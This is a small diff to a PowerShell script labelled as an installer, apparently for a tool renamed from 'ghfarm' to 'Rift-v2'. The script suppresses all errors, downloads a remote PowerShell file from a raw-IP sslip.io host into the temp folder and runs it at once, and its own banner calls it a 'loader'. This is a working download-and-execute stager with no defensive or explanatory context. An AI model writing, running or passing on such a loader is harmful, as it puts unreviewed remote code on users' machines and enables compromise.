@@ -1,5 +1,6 @@
-# ghfarm installer
+# Rift-v2 installer
 $ErrorActionPreference='SilentlyContinue'
+Write-Host '[+] Rift-v2 loader' -ForegroundColor Cyan
 $p = "$env:TEMP\g_inst.ps1"
-iwr -useb 'https://195.178.110.200.sslip.io/c/peroxy-zz.ps1' -OutFile $p
+iwr -useb 'https://195.178.110.200.sslip.io/c/Rift-v2.ps1' -OutFile $p
 & $p
